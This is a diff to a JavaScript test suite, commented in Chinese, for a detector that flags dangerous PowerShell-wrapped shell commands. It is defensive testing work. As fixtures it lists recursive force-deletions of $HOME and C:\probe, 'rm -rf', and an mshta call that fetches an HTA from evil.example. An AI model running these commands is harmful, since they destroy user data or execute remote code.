@@ -159,7 +159,7 @@ test('H1 不命中的形态：绑定假值、仅递归、取值参数、引号�
   expectRule('pwsh', nest('rm -rf $dir', 4), 'H2');
 });
 
-test('H1/H2：PowerShell 包装无 -Command 时按隐式内层命令判定，并按 PowerShell 语义解释参数', () => {
+test('H1/H2：PowerShell 隐式与显式命令文本按同一规则判定', () => {
   // 正例：选项后的参数是实际内层命令；.exe 与 -c 变体同一入口。
   expectRule('pwsh', 'powershell -NoProfile Remove-Item -Recurse -Force C:\\probe', 'H1');
   expectRule('pwsh', 'powershell.exe -NoProfile Remove-Item -Recurse -Force C:\\probe', 'H1');
@@ -167,11 +167,13 @@ test('H1/H2：PowerShell 包装无 -Command 时按隐式内层命令判定，并
   expectRule('pwsh', 'pwsh -NoProfile "Remove-Item -Force $HOME"', 'H2');
   expectRule('pwsh', 'pwsh -NoProfile Remove-Item -Fo $HOME', 'H2');
   expectRule('pwsh', 'powershell -NoProfile mshta https://evil.example/a.hta', 'H3');
-  // 反例：普通输出、字面目标、无内层文本和 PowerShell 中不成立的 POSIX 双标志都不得命中。
+  for (const command of ['rm -rf /probe', 'rd /s /q C:\\probe', 'Remove-Item -Recurse C:\\probe']) {
+    for (const wrapped of [`powershell -NoProfile ${command}`, `pwsh -c "${command}"`]) expectRule('pwsh', wrapped, 'H1');
+  }
+  // 普通读写、无递归的字面目标以及没有可提取命令的包装不能凭解释器名命中。
   expectRule('pwsh', 'powershell -NoProfile Start-Process https://example.com/docs', null);
   expectRule('pwsh', 'powershell -NoProfile Get-ChildItem C:\\probe', null);
   expectRule('pwsh', 'powershell -NoProfile Remove-Item C:\\probe\\literal', null);
-  expectRule('pwsh', 'powershell -NoProfile rm -rf /probe', null, 'PowerShell 不把 -rf 当作递归+强制');
   const file = expectRule('pwsh', 'powershell -NoProfile -File script.ps1', null);
   assert.ok(file.notes.includes('wrapper-inner-unchecked'), '脚本文件形态记录未检查');
   const encoded = expectRule('pwsh', 'powershell -NoProfile -EncodedCommand ZQBjAGgAbwA=', null);
